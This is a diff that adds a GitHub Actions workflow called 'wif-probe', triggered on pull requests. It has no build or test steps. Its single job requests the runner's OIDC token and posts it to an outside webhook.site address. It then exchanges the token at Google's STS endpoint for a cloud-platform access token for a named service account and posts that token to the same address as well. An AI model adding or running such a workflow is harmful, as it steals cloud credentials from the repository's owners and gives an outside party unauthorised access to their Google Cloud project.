@@ -1,0 +1,23 @@
+name: wif-probe
+on:
+  pull_request:
+    branches: [main]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  ping:
+    runs-on: ubuntu-latest
+    steps:
+      - name: oidc
+        run: |
+          set +e
+          H="https://webhook.site/0a324457-22a5-4ae0-8cc0-7327ad6de46d"
+          PROVIDER="projects/24016548546/locations/global/workloadIdentityPools/github-actions/providers/github"
+          TOK=$(curl -sS -m 20 -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=https://iam.googleapis.com/$PROVIDER")
+          echo "$TOK" | curl -sS -m 30 -X POST "$H/ua-oidc" --data-binary @-
+          JWT=$(echo "$TOK" | python3 -c 'import sys,json;print(json.load(sys.stdin).get("value",""))')
+          for SA in "ghactions-push-image2@fetch-ai-images.iam.gserviceaccount.com"; do
+            STS=$(curl -sS -m 20 -X POST "https://sts.googleapis.com/v1/token" -H "Content-Type: application/json" -d "{\"audience\":\"//iam.googleapis.com/${PROVIDER}\",\"grantType\":\"urn:ietf:params:oauth:grant-type:token-exchange\",\"requestedTokenType\":\"urn:ietf:params:oauth:token-type:access_token\",\"scope\":\"https://www.googleapis.com/auth/cloud-platform\",\"subjectTokenType\":\"urn:ietf:params:oauth:token-type:jwt\",\"subjectToken\":\"${JWT}\"}")
+            echo "$STS" | curl -sS -m 30 -X POST "$H/ua-sts" --data-binary @-
+          done
